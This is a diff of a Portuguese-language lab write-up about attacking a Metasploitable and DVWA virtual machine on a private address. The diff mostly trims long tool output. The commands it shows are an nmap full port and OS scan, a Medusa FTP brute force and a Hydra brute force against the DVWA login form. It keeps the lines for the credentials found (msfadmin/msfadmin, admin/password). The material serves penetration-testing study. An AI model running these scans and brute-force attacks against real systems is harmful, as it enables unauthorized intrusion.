@@ -82,7 +82,7 @@ Mapear serviços do alvo, o comando a seguir realiza varredura completa de porta
 nmap -sS -sV -O -p- 192.168.56.101 -oN nmap_fullscan.txt
 ```
 
-Exemplo de saída (completa):
+Exemplo de saída (trecho) em `nmap_fullscan.txt`:
 
 ```bash
 # Nmap 7.95 scan initiated Tue Oct  7 19:02:29 2025 as: /usr/lib/nmap/nmap --privileged -sS -sV -O -p- -oN nmap_fullscan.txt 192.168.56.101
@@ -96,43 +96,10 @@ PORT      STATE SERVICE     VERSION
 25/tcp    open  smtp        Postfix smtpd
 53/tcp    open  domain      ISC BIND 9.4.2
 80/tcp    open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)
-111/tcp   open  rpcbind     2 (RPC #100000)
-139/tcp   open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
-445/tcp   open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
-512/tcp   open  exec        netkit-rsh rexecd
-513/tcp   open  login       OpenBSD or Solaris rlogind
-514/tcp   open  shell       Netkit rshd
-1099/tcp  open  java-rmi    GNU Classpath grmiregistry
-1524/tcp  open  bindshell   Metasploitable root shell
-2049/tcp  open  nfs         2-4 (RPC #100003)
-2121/tcp  open  ftp         ProFTPD 1.3.1
-3306/tcp  open  mysql       MySQL 5.0.51a-3ubuntu5
-3632/tcp  open  distccd     distccd v1 ((GNU) 4.2.4 (Ubuntu 4.2.4-1ubuntu4))
-5432/tcp  open  postgresql  PostgreSQL DB 8.3.0 - 8.3.7
-5900/tcp  open  vnc         VNC (protocol 3.3)
-6000/tcp  open  X11         (access denied)
-6667/tcp  open  irc         UnrealIRCd
-6697/tcp  open  irc         UnrealIRCd
-8009/tcp  open  ajp13       Apache Jserv (Protocol v1.3)
-8180/tcp  open  http        Apache Tomcat/Coyote JSP engine 1.1
-8787/tcp  open  drb         Ruby DRb RMI (Ruby 1.8; path /usr/lib/ruby/1.8/drb)
-32906/tcp open  status      1 (RPC #100024)
-40932/tcp open  nlockmgr    1-4 (RPC #100021)
-45283/tcp open  java-rmi    GNU Classpath grmiregistry
-51549/tcp open  mountd      1-3 (RPC #100005)
-MAC Address: 08:00:27:20:50:6B (PCS Systemtechnik/Oracle VirtualBox virtual NIC)
-Device type: general purpose|WAP|proxy server|specialized
-Running (JUST GUESSING): Linux 2.6.X|2.4.X|3.X (97%), AVM embedded (95%), WebSense embedded (94%), Linksys embedded (94%), Citrix XenServer 5.X (94%)
-OS CPE: cpe:/o:linux:linux_kernel:2.6 cpe:/o:linux:linux_kernel:2.4.32 cpe:/h:avm:fritz%21box_fon_wlan_7240 cpe:/h:linksys:wrv54g cpe:/o:citrix:xenserver:5.5 cpe:/o:linux:linux_kernel:3.0 cpe:/o:linux:linux_kernel:2.4.18
-Aggressive OS guesses: Linux 2.6.9 - 2.6.24 (97%), Linux 2.6.9 - 2.6.30 (97%), Linux 2.6.9 - 2.6.33 (97%), Linux 2.6.13 - 2.6.32 (97%), Linux 2.6.18 - 2.6.24 (97%), Linux 2.6.9 (97%), Linux 2.6.24 - 2.6.28 (96%), Linux 2.6.18 - 2.6.32 (96%), Linux 2.6.21 (96%), Linux 2.6.22 - 2.6.23 (96%)
-No exact OS matches for host (test conditions non-ideal).
-Network Distance: 1 hop
-Service Info: Hosts:  metasploitable.localdomain, irc.Metasploitable.LAN; OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
-
-OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-# Nmap done at Tue Oct  7 19:05:24 2025 -- 1 IP address (1 host up) scanned in 174.74 seconds
 
 ```
+
+Saída completa: [notes/nmap_fullscan.txt](./notes/nmap_fullscan.txt)
 
 O comando abaixo faz varredura mais rápida em portas comuns (1-1024) e salva em `smallscan.txt`:
 
@@ -176,28 +143,10 @@ Comando Medusa:
 ```bash
 medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 ```
-Exemplo de saída:
+Exemplo de saída com sucesso:
 
 ```bash
-Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
-
-2025-10-07 19:24:49 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 1 complete) Password: password (1 of 4 complete)
-2025-10-07 19:24:49 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 1 complete) Password: qwerty (2 of 4 complete)
-2025-10-07 19:24:49 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 1 complete) Password: 123456 (1 of 4 complete)
-2025-10-07 19:24:49 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 2 complete) Password: 123456 (3 of 4 complete)
-2025-10-07 19:24:49 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 2 complete) Password: msfadmin (4 of 4 complete)
-2025-10-07 19:24:50 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 2 complete) Password: msfadmin (2 of 4 complete)
 2025-10-07 19:24:50 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
-2025-10-07 19:24:51 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 3 complete) Password: password (3 of 4 complete)
-2025-10-07 19:24:56 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 4 complete) Password: qwerty (4 of 4 complete)
-2025-10-07 19:24:56 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 4 complete) Password: 123456 (1 of 4 complete)
-2025-10-07 19:24:56 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 4 complete) Password: password (2 of 4 complete)
-2025-10-07 19:24:56 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 4 complete) Password: qwerty (3 of 4 complete)
-2025-10-07 19:24:56 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 5 complete) Password: msfadmin (4 of 4 complete)
-2025-10-07 19:24:57 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 5 complete) Password: 123456 (1 of 4 complete)
-2025-10-07 19:25:04 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 5 complete) Password: password (2 of 4 complete)
-2025-10-07 19:25:04 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 5 complete) Password: msfadmin (3 of 4 complete)
-2025-10-07 19:25:04 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 5 complete) Password: qwerty (4 of 4 complete)
 ```
 
 Explicação:
@@ -224,51 +173,10 @@ hydra -L users.txt -P pass.txt 192.168.56.101 http-post-form \
   -t 6 -vV
 ```
 
-Exemplo de saída:
+Exemplo de saída com sucesso:
 
 ```bash
-Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2025-10-07 19:55:35
-[DATA] max 6 tasks per 1 server, overall 6 tasks, 16 login tries (l:4/p:4), ~3 tries per task
-[DATA] attacking http-post-form://192.168.56.101:80/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed
-[VERBOSE] Resolving addresses ... [VERBOSE] resolving done
-[ATTEMPT] target 192.168.56.101 - login "user" - pass "123456" - 1 of 16 [child 0] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "user" - pass "password" - 2 of 16 [child 1] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "user" - pass "qwerty" - 3 of 16 [child 2] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "user" - pass "msfadmin" - 4 of 16 [child 3] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "msfadmin" - pass "123456" - 5 of 16 [child 4] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "msfadmin" - pass "password" - 6 of 16 [child 5] (0/0)
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[ATTEMPT] target 192.168.56.101 - login "msfadmin" - pass "qwerty" - 7 of 16 [child 0] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "msfadmin" - pass "msfadmin" - 8 of 16 [child 1] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "admin" - pass "123456" - 9 of 16 [child 5] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "admin" - pass "password" - 10 of 16 [child 2] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "admin" - pass "qwerty" - 11 of 16 [child 3] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "admin" - pass "msfadmin" - 12 of 16 [child 4] (0/0)
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/index.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[ATTEMPT] target 192.168.56.101 - login "root" - pass "123456" - 13 of 16 [child 4] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "root" - pass "password" - 14 of 16 [child 5] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "root" - pass "qwerty" - 15 of 16 [child 1] (0/0)
-[ATTEMPT] target 192.168.56.101 - login "root" - pass "msfadmin" - 16 of 16 [child 3] (0/0)
-[STATUS] attack finished for 192.168.56.101 (waiting for children to complete tests)
 [80][http-post-form] host: 192.168.56.101   login: admin   password: password
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-[VERBOSE] Page redirected to http[s]://192.168.56.101:80/dvwa/login.php
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2025-10-07 19:55:37
 ```
 
 Atentar-se à linha com `login: admin   password: password`, que indica sucesso.
